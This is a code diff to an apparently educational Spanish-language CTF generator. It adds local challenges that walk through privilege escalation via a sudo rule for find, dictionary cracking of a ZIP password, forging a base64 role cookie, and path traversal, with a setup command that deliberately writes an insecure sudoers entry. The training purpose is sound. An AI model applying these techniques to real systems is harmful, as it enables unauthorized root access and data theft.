@@ -15,7 +15,7 @@ def hechos():
     return sorted(set(open(P).read().split())) if os.path.exists(P) else []
 
 def resumen():
-    h = hechos()
+    h = [x for x in hechos() if x.startswith("reto")]
     print("Progreso: %%d/%%d retos superados (%%s)" %% (len(h), TOTAL, ", ".join(h) or "ninguno"))
 
 f = " ".join(sys.argv[1:]).strip()
@@ -133,6 +133,38 @@ RETOS = [
              "2) Texto legible dentro:             $ strings descarga.dat",
              "3) Mira los bytes:                   $ xxd descarga.dat | head",
              "4) Si algo parece base64, decodificalo: $ echo '...' | base64 -d"]),
+
+ dict(n=10, nombre="Reto 10 · Escalada de privilegios", desc="Pasa de usuario limitado a root con sudo mal configurado", icon="⬆️", colors=["#b91c1c","#1c1917"],
+      flag="GLL{sudo_find_es_root}", pre=["sudo sh -c 'id invitado >/dev/null 2>&1 || useradd -m -s /bin/bash invitado; echo invitado:invitado | chpasswd; echo \"invitado ALL=(root) NOPASSWD: /usr/bin/find\" > /etc/sudoers.d/invitado; chmod 440 /etc/sudoers.d/invitado; echo \"Bandera: GLL{sudo_find_es_root}\" > /root/flag.txt; chmod 600 /root/flag.txt'"],
+      intro=["Se ha creado el usuario 'invitado' (clave: invitado), sin privilegios. En /root/flag.txt esta la bandera.",
+             "Tu usuario normal ya es administrador; el reto es hacerlo COMO invitado, como haria un atacante:",
+             "1) Cambia de usuario:                $ su - invitado",
+             "2) Que puede ejecutar con sudo?:     $ sudo -l",
+             "3) Ese programa permite ejecutar comandos... busca 'find -exec' (GTFOBins):",
+             "                                     $ sudo find /root -name flag.txt -exec cat {} \\;",
+             "Leccion: dar sudo a un programa que ejecuta otros programas equivale a dar root.",
+             "Cuando termines escribe 'exit' para volver a tu usuario y ejecuta comprobar.py."]),
+ dict(n=11, nombre="Reto 11 · ZIP con clave", desc="Rompe la clave de un ZIP con un diccionario", icon="🗜", colors=["#ca8a04","#422006"],
+      flag="GLL{zip_cae_con_diccionario}", setup="mk.py", extra={"pass.txt": "\n".join(PASS) + "\n"},
+      intro=["secreto.zip esta protegido con contrasena. Dentro hay una nota con la bandera.",
+             "1) Mira que es:                      $ file secreto.zip ; unzip -l secreto.zip",
+             "2) Ataque de diccionario:            $ fcrackzip -u -D -p pass.txt secreto.zip",
+             "3) Abrelo con la clave:              $ unzip -P <clave> secreto.zip && cat nota.txt",
+             "Alternativa con John:                $ zip2john secreto.zip > h.txt ; john --wordlist=pass.txt h.txt"]),
+ dict(n=12, nombre="Reto 12 · Cookie manipulable", desc="Entra al panel admin cambiando tu cookie (puerto 8084)", icon="🍪", colors=["#c2410c","#431407"],
+      flag="GLL{cookies_en_el_cliente_no_se_confian}", server=True, port=8084,
+      intro=["La intranet http://localhost:8084 guarda tu rol en una cookie. /admin solo deja pasar a administradores.",
+             "1) Mira la cookie que te dan:        $ curl -si localhost:8084/ | grep -i set-cookie",
+             "2) Intenta entrar:                   $ curl -s localhost:8084/admin",
+             "3) La cookie parece base64: decodificala ($ echo '...' | base64 -d), cambia el rol y vuelve a codificar:",
+             "                                     $ curl -s -H \"Cookie: rol=$(echo -n admin | base64)\" localhost:8084/admin"]),
+ dict(n=13, nombre="Reto 13 · Path traversal", desc="Lee ficheros fuera de la carpeta publica (puerto 8085)", icon="📁", colors=["#0d9488","#042f2e"],
+      flag="GLL{path_traversal_clasico}", server=True, port=8085,
+      intro=["El visor http://localhost:8085/ver?f=info.txt lee ficheros de la carpeta 'publico'. La bandera esta en la carpeta 'secreto', un nivel por encima.",
+             "1) Uso normal:                       $ curl -s 'localhost:8085/ver?f=info.txt'",
+             "2) Mira el mensaje de error con un fichero que no existe: te dice la ruta real.",
+             "3) Sube de nivel con ../ :           $ curl -s 'localhost:8085/ver?f=../secreto/flag.txt'",
+             "Leccion: nunca concatenes lo que escribe el usuario en una ruta sin validarla."]),
 ]
 
 MK = {
@@ -152,6 +184,15 @@ os.makedirs(sec)
 f = os.path.join(sec, "notas_antiguas.txt")
 open(f, "w").write("Notas del administrador anterior\\nclave: GLL{find_grep_y_chmod}\\n")
 os.chmod(f, 0)
+''',
+ 11: '''import os, subprocess
+b = os.path.dirname(os.path.abspath(__file__))
+d = os.path.dirname(b)
+open(os.path.join(d, "nota.txt"), "w").write("Nota interna\nBandera: GLL{zip_cae_con_diccionario}\n")
+z = os.path.join(d, "secreto.zip")
+if os.path.exists(z): os.remove(z)
+subprocess.run(["zip", "-q", "-P", "fantasma", z, "nota.txt"], cwd=d, check=True)
+os.remove(os.path.join(d, "nota.txt"))
 ''',
  9: '''import base64, os, random, struct, zlib
 b = os.path.dirname(os.path.abspath(__file__))
@@ -181,6 +222,8 @@ for r in RETOS:
     if r.get("setup"):
         files[".srv/mk.py"] = MK[n]
         pre = ['python3 "$PWD/.srv/mk.py"']
+    if r.get("pre"):
+        pre = r["pre"]
     intro = r["intro"] + ["Al terminar:  $ python3 comprobar.py 'GLL{...}'   (verifica tu bandera y cuenta tu progreso)"]
     body = f'''// SPDX-License-Identifier: MIT
 // Ghost Academy: reto {n} (generado por desktop/gen_retos.py).
@@ -204,7 +247,7 @@ export default tool({{
 import { defineGroup } from "../types.ts";
 ''' + "".join(f'import reto{r["n"]} from "./retos/reto{r["n"]}.ts";\n' for r in RETOS) + '''
 export default defineGroup({
-	id: "retos", title: "Retos", desc: "%d CTF locales con bandera: reconocimiento, web, SQLi, fuerza bruta, netcat, logs, hashes, forense",
+	id: "retos", title: "Retos", desc: "%d CTF locales con bandera: reconocimiento, web, SQLi, fuerza bruta, netcat, logs, hashes, forense, privilegios, ZIP, cookies, path traversal",
 	// Una bandera.
 	icon: { svg: '<path fill="currentColor" d="M6 2h2v20H6z"/><path fill="currentColor" d="M9 3h11l-3 4.5L20 12H9z"/>' },
 	colors: ["#f59e0b", "#451a03"],
